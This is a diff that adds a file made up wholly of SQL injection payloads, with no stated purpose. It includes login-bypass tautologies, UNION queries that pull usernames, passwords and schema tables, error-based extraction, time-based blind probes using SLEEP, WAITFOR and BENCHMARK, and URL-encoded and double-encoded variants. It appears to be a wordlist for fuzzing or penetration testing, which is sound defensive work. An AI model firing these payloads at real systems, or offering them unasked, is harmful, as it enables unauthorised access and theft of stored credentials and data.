@@ -1,0 +1,58 @@
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' #
+' OR 1=1 --
+" OR 1=1 --
+' OR 'a'='a
+admin' --
+admin' #
+' OR 1=1 LIMIT 1 --
+') OR ('1'='1
+" OR ""="
+' OR 1=1 /*
+1 OR 1=1
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1
+1' AND '1'='2
+' UNION SELECT NULL --
+' UNION SELECT username,password FROM users --
+' UNION SELECT 1,2,3 --
+' UNION ALL SELECT NULL,NULL --
+1 UNION SELECT database(),user(),version() --
+' UNION SELECT table_name FROM information_schema.tables --
+' UNION SELECT column_name FROM information_schema.columns --
+' AND extractvalue(1,concat(0x7e,version())) --
+' AND updatexml(1,concat(0x7e,database()),1) --
+' AND (SELECT COUNT(*) FROM users)>0 --
+' AND SLEEP(5) --
+' OR SLEEP(5) --
+1 AND SLEEP(5)
+'; WAITFOR DELAY '0:0:5' --
+1; SELECT SLEEP(5) --
+' AND BENCHMARK(5000000,MD5(1)) --
+' OR 1=1#
+%27%20OR%201%3D1%20--
+%27%20UNION%20SELECT%20NULL--
+%2527%2520OR%25201%253D1
+%27%20AND%20SLEEP%285%29--
+%22%20OR%201%3D1%20--
+%27%3B%20SELECT%20SLEEP%285%29--
+%27%20UNION%20ALL%20SELECT%20NULL--
+%27%20AND%201%3D2--
+%27%20OR%20%27a%27%3D%27a
+1' ORDER BY 1--
+1' ORDER BY 2--
+1' ORDER BY 3--
+1' GROUP BY 1--
+' HAVING 1=1 --
+' AND EXISTS(SELECT 1 FROM users) --
+' OR EXISTS(SELECT * FROM accounts) --
+' AND SUBSTRING(version(),1,1)='5' --
+' AND ASCII(SUBSTRING(database(),1,1))>64 --
+1; SELECT * FROM users --
+1' UNION SELECT NULL,NULL,NULL--
+') UNION SELECT NULL,NULL--
+' OR 1=1 LIMIT 1 OFFSET 0 --
+' AND 1=(SELECT 1) --
+' OR (SELECT COUNT(*) FROM users)>0 --
